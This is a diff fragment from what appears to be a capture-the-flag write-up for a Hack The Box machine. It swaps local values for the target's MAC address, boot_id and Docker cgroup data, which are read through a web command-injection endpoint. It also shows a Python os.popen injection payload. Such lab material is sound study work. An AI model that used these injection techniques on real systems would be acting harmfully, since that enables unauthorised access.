@@ -221,24 +221,36 @@ __import__('os').popen('whoami').read();
 ```
 ┌──(kali㉿kali)-[~]
 └─$ cat /sys/class/net/eth0/address
-08:00:27:43:73:bc
+02:42:ac:11:00:05
 
->>> print(0x0800274373bc)
-8796751754172
+>>> print(0x0242ac110005)
+2485377892357
 
 
 -----
 ┌──(kali㉿kali)-[~]
 └─$ cat /proc/sys/kernel/random/boot_id
-c3476d0d-d6bf-44fc-8ca2-d67dfa9db008
-
-┌──(kali㉿kali)-[~]
-└─$ cat /proc/self/cgroup              
-0::/user.slice/user-1000.slice/session-7.scope
+0859fd53-ef96-4924-8a48-1ba37afb764c
+            
+$ cat /proc/self/cgroup 
+http://opensource.htb/cmd?cmd=cat /proc/self/cgroup 
+12:memory:/docker/f21495246fb224b86b44d79d737b662093cd06ab0c48ee6624bf355a57dfaa58
+11:devices:/docker/f21495246fb224b86b44d79d737b662093cd06ab0c48ee6624bf355a57dfaa58
+10:pids:/docker/f21495246fb224b86b44d79d737b662093cd06ab0c48ee6624bf355a57dfaa58
+9:rdma:/
+8:hugetlb:/docker/f21495246fb224b86b44d79d737b662093cd06ab0c48ee6624bf355a57dfaa58
+7:cpuset:/docker/f21495246fb224b86b44d79d737b662093cd06ab0c48ee6624bf355a57dfaa58
+6:perf_event:/docker/f21495246fb224b86b44d79d737b662093cd06ab0c48ee6624bf355a57dfaa58
+5:net_cls,net_prio:/docker/f21495246fb224b86b44d79d737b662093cd06ab0c48ee6624bf355a57dfaa58
+4:blkio:/docker/f21495246fb224b86b44d79d737b662093cd06ab0c48ee6624bf355a57dfaa58
+3:freezer:/docker/f21495246fb224b86b44d79d737b662093cd06ab0c48ee6624bf355a57dfaa58
+2:cpu,cpuacct:/docker/f21495246fb224b86b44d79d737b662093cd06ab0c48ee6624bf355a57dfaa58
+1:name=systemd:/docker/f21495246fb224b86b44d79d737b662093cd06ab0c48ee6624bf355a57dfaa58
+0::/system.slice/snap.docker.dockerd.service
                                                 
 ```
 
-c3476d0d-d6bf-44fc-8ca2-d67dfa9db008session-7.scope
+0859fd53-ef96-4924-8a48-1ba37afb764c
 
 
 
